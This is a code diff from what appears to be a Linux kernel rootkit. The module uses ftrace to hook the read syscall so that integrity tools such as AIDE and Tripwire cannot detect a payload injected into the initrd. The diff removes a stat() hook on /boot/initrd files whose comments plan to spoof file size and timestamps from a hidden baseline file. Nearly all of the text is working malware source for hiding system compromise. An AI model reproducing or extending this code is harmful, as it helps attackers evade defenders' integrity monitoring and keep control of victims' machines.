@@ -2,9 +2,8 @@
  * FIM tools (AIDE, Tripwire, auditd hash checks) cannot detect the
  * LKM payload injected into the initrd by inject_initrd.sh.
  *
- * Hook context: ftrace IPMODIFY on __x64_sys_read/__x64_sys_newstat —
- * called from PROCESS context (the syscall path), never from softirq
- * or atomic context.
+ * Hook context: ftrace IPMODIFY on __x64_sys_read — called from
+ * PROCESS context (the syscall path), never from softirq or atomic context.
  *
  * Fix note: the original implementation used d_path() to resolve the
  * full path of the file being read/stat'd.  d_path() calls
@@ -101,54 +100,6 @@ static notrace asmlinkage ssize_t hook_read(const struct pt_regs *regs)
 
 out:
     fdput(f);
-    return ret;
-}
-
-/* ----------------------------------------------------------------- stat hook */
-
-static asmlinkage long (*orig_newstat)(const struct pt_regs *regs);
-
-/*
- * hook_newstat — intercept stat() on /boot/initrd* files.
- *
- * stat() delivers a user-space filename; we use strncpy_from_user to
- * read it (no dentry available at the syscall entry point before the
- * vfs lookup).  dentry_path_raw is used in hook_read above where an
- * fd → struct file is available.
- */
-static notrace asmlinkage long hook_newstat(const struct pt_regs *regs)
-{
-    const char __user *filename = (const char __user *)regs->di;
-    char *buf;
-    long copied;
-    long ret;
-
-    ret = orig_newstat(regs);
-    if (ret != 0)
-        return ret;
-
-    if (!filename)
-        return ret;
-
-    buf = __getname();
-    if (!buf)
-        return ret;
-
-    copied = strncpy_from_user(buf, filename, PATH_MAX - 1);
-    if (copied < 0)
-        goto out;
-    buf[PATH_MAX - 1] = '\0';
-
-    if (strncmp(buf, "/boot/initrd", 12) != 0 &&
-        strncmp(buf, "/initrd",       7) != 0)
-        goto out;
-
-    /* Identified as a stat of an initrd file.  Pass through for now;
-     * extend here to spoof st_size / st_mtim to the pre-injection
-     * baseline saved by install.sh in a hidden sidecar file. */
-
-out:
-    __putname(buf);
     return ret;
 }
 
